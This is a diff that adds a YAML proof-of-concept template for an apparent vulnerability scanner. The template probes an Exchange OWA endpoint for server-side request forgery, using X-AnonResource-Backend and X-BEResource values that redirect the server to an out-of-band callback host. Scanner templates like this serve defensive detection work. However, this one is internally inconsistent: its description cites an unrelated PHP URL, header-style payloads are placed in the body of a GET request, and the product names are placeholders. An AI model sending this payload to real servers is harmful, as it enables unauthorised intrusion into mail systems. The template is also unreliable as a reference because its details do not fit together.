@@ -1,0 +1,70 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3017
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /owa/auth/x.js
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: X-AnonResource=true; X-AnonResource-Backend=$oobDomain/ecp/default.flt?~3; X-BEResource=$oobDomain/owa/auth/logon.aspx?~3;
+    AdditionalParams: ""
+    Remark: 探测请求：SSRF 参数指向反连地址（$oobDomain 由引擎注入）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-918
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - ssrf
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 近期漏洞复现（含 POC）
+    Description: |-
+      http://xxx.xxx.xxx/mobile/auth_mobi.php?isAvatar=1&uid=1&P_VER=0
+      SSRF 参数指向反连地址（$oobDomain 由引擎注入），反连平台按 token 命中即判定。
+      目标无法出网或反连平台未配置时漏报（安全侧失败）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: 近期漏洞复现（含 POC）
+  en:
+    Name: POC SSRF (OOB)
+    Description: |-
+      The SSRF parameter points at the OOB address ($oobDomain injected by the engine); a token callback confirms it.
+      Misses on targets without egress or when the OOB platform is not configured.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: POC
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
